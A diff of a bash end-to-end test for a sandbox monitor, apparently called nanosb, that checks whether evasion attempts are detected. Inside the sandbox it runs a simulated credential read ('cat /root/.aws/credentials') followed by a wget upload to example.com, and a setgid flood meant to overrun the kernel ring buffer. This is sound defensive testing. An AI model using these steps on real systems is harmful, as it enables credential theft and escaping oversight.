@@ -9,11 +9,18 @@
 #   credential read, then upload            -> seq.read_then_send (live + offline)
 #   fake private-key banner on the console  -> key body redacted
 #   secret in a terminal window title (OSC) -> token redacted
-#   run that tries to turn monitoring off   -> refused by the host policy floor
-#   event flood (200k audited syscalls)     -> counted (sensor.lost), sensor.health
-#   32-bit (i386) binary                    -> cannot run (no IA32 emulation)
-# The kernel-sensor cases (killing the relay, io_uring, user namespaces) are
-# in proc-e2e.sh.
+#   event flood (4 x 150k setgid calls)     -> every call recorded or counted:
+#                                              recorded + kernel ring-buffer loss
+#                                              (sensor.lost, source proc, the
+#                                              relay's kernel counter) + host
+#                                              drops/rate limit = calls made;
+#                                              sensor.health
+#   32-bit (i386 / ARM EABI) binary         -> cannot run (no compat syscalls)
+# The kernel-sensor cases (killing the relay, io_uring, user namespaces,
+# impersonating the relay) are in proc-e2e.sh; tampering with the sensor in
+# ksensor-tamper-e2e.sh. Host policy files are defaults only now (design
+# 2026-12-21 §5.3): the old "--no-monitor refused by a policy floor" case is
+# gone; layers-e2e.sh checks that such policies still load.
 #
 # Usage: evasion-e2e.sh <nanosb binary>
 set -euo pipefail
@@ -53,14 +60,27 @@ sleep 8   # let the workload's probes finish
 # Credential read, then an upload to a destination on the internet.
 "$BIN" exec "$NAME" -- cat /root/.aws/credentials >/dev/null
 "$BIN" exec "$NAME" -- wget -q -T 5 -O /dev/null --post-data=x http://example.com/upload || true
-# Flood: 200k audited syscalls (setgid to the same gid) in a few seconds, far
-# above the per-source rate: each becomes a proc.priv event.
+# Flood: 4 processes x 150k setgid calls (to the same gid) in a few
+# seconds, each a proc.priv record: far above the host's per-source rate
+# and enough to overrun the kernel ring buffer.
+FLOOD_N=150000
 "$BIN" exec "$NAME" -- python3 -c '
-import os, time
-g = os.getgid(); t = time.time()
-for _ in range(200000):
-    os.setgid(g)
-print("flood_secs=%.2f" % (time.time() - t))' || true
+import os, sys, time
+n = int(sys.argv[1]); kids = []
+for _ in range(4):
+    pid = os.fork()
+    if pid == 0:
+        g = os.getgid()
+        for _ in range(n):
+            os.setgid(g)
+        os._exit(0)
+    kids.append(pid)
+t = time.time()
+for k in kids:
+    os.waitpid(k, 0)
+print("flood_pids=" + ",".join(map(str, kids)))
+print("flood_secs=%.2f" % (time.time() - t))' "$FLOOD_N" > /tmp/evasion-flood.txt || true
+cat /tmp/evasion-flood.txt
 # 32-bit syscalls: a tiny 32-bit ELF that only calls exit(0): i386 (int 0x80)
 # on an x86_64 guest, ARM EABI (svc #0) on an aarch64 guest.
 "$BIN" exec "$NAME" -- python3 -c '
@@ -87,23 +107,12 @@ for _ in $(seq 1 30); do grep -q '"state": *"stopped"' "$SBX/state.json" 2>/dev/
 "$BIN" activity show "$NAME" --json > /tmp/evasion-events.jsonl
 "$BIN" activity detect "$NAME" --json > /tmp/evasion-findings.json
 
-# A run that tries to turn monitoring off under a host policy that requires it.
-POLICY_DIR=$(mktemp -d); chmod 700 "$POLICY_DIR"
-printf 'enabled: true\n' > "$POLICY_DIR/policy.yml"; chmod 600 "$POLICY_DIR/policy.yml"
-set +e
-NANOSB_MONITOR_POLICY="$POLICY_DIR/policy.yml" "$BIN" run --name "$NAME-off" --no-monitor --timeout 60 \
-  docker.io/library/alpine:latest /bin/true > /tmp/evasion-off.log 2>&1
-OFF_RC=$?
-set -e
-"$BIN" rm -f "$NAME-off" >/dev/null 2>&1 || true
-
 X64_RC=0
 echo "--- i386 ELF exit $I386_RC:"; tail -3 /tmp/evasion-i386.log
-echo "--- --no-monitor under policy (exit $OFF_RC):"; tail -3 /tmp/evasion-off.log
 
-python3 - "$SBX" "$OFF_RC" "$I386_RC" "$X64_RC" "$KEYBODY" "$GHTOKEN" "$AWSKEY" <<'PY'
+python3 - "$SBX" "$FLOOD_N" "$I386_RC" "$X64_RC" "$KEYBODY" "$GHTOKEN" "$AWSKEY" <<'PY'
 import json, os, sys
-sbx, off_rc, i386_rc, x64_rc, *secrets = sys.argv[1], int(sys.argv[2]), int(sys.argv[3]), int(sys.argv[4]), *sys.argv[5:]
+sbx, flood_n, i386_rc, x64_rc, *secrets = sys.argv[1], int(sys.argv[2]), int(sys.argv[3]), int(sys.argv[4]), *sys.argv[5:]
 fail = []
 def need(c, what):
     print(("ok   " if c else "FAIL ") + what)
@@ -123,15 +132,24 @@ for name, sub in [("activity directory", "activity"), ("supervisor logs", "logs"
     hits = [(f, s[:8]) for f in os.listdir(root) for s in secrets
             if s.encode() in open(os.path.join(root, f), "rb").read()]
     need(not hits, f"key body, window-title token and AWS key absent from the {name} {hits}")
-off_log = open("/tmp/evasion-off.log").read()
+flood = dict(l.strip().split("=", 1) for l in open("/tmp/evasion-flood.txt") if "=" in l)
+pids = {int(p) for p in flood.get("flood_pids", "").split(",") if p}
+calls = flood_n * len(pids)
+recorded = sum(1 for e in ev if e["kind"] == "proc.priv" and e.get("op") == "setgid" and e.get("pid") in pids)
 lost = [e for e in ev if e["kind"] == "sensor.lost"]
-need(any(e.get("source") == "host" and "proc" in (e.get("rate_limited") or {}) for e in lost)
-     or any(e.get("source") == "proc" for e in lost),
-     f"flood is counted, not silently lost ({[{k: e.get(k) for k in ('source','rate_limited','count')} for e in lost][:3]})")
+kernel_lost = sum(int(e.get("count", 0)) for e in lost if e.get("source") == "proc" and e.get("reason") == "kernel")
+host = sum(int((e.get(f) or {}).get("proc", 0)) for e in lost if e.get("source") == "host"
+           for f in ("dropped", "rate_limited"))
+accounted = recorded + kernel_lost + host
+print(f"flood: {calls} calls in {flood.get('flood_secs')} s; recorded {recorded}, kernel ring-buffer loss "
+      f"{kernel_lost} (sensor.lost from the relay's kernel counter), host drops/rate limit {host}")
+need(len(pids) == 4, f"flood ran ({flood})")
+# Other proc records (the exec session, python's start) may be lost too, so
+# the counts may exceed the flood by a little, never fall short of it.
+need(calls <= accounted <= calls * 1.01, f"every flood call recorded or counted ({accounted} of {calls})")
+need(kernel_lost > 0, f"the flood overran the kernel ring buffer and the loss was reported ({kernel_lost})")
 need("sensor.health" in offline, "flood -> sensor.health finding")
 need(i386_rc != 0, f"a 32-bit binary (i386 / ARM EABI) cannot run (exit {i386_rc})")
-need(off_rc != 0 and "requires activity monitoring" in off_log,
-     f"--no-monitor refused by the host policy floor (exit {off_rc})")
 sys.exit(1 if fail else 0)
 PY
-echo "PASS: evasion suite on Linux/KVM"
+echo "PASS: evasion suite"
